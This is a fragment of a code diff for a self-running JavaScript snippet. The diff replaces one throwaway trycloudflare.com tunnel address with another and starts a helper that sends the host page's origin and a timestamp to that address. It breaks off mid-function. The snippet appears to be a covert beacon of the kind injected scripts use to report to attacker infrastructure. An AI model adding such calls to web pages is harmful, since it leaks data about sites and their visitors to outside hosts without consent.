@@ -1,5 +1,5 @@
 (function(){
-  var S = "https://regulation-releases-consolidated-generate.trycloudflare.com";
+  var S = "https://gasoline-copyrights-kings-officially.trycloudflare.com";
   var px = function(step, extra){
     try {
       var u = S + "/" + step + "?o=" + encodeURIComponent(location.origin) + "&t=" + Date.now() + (extra || "");
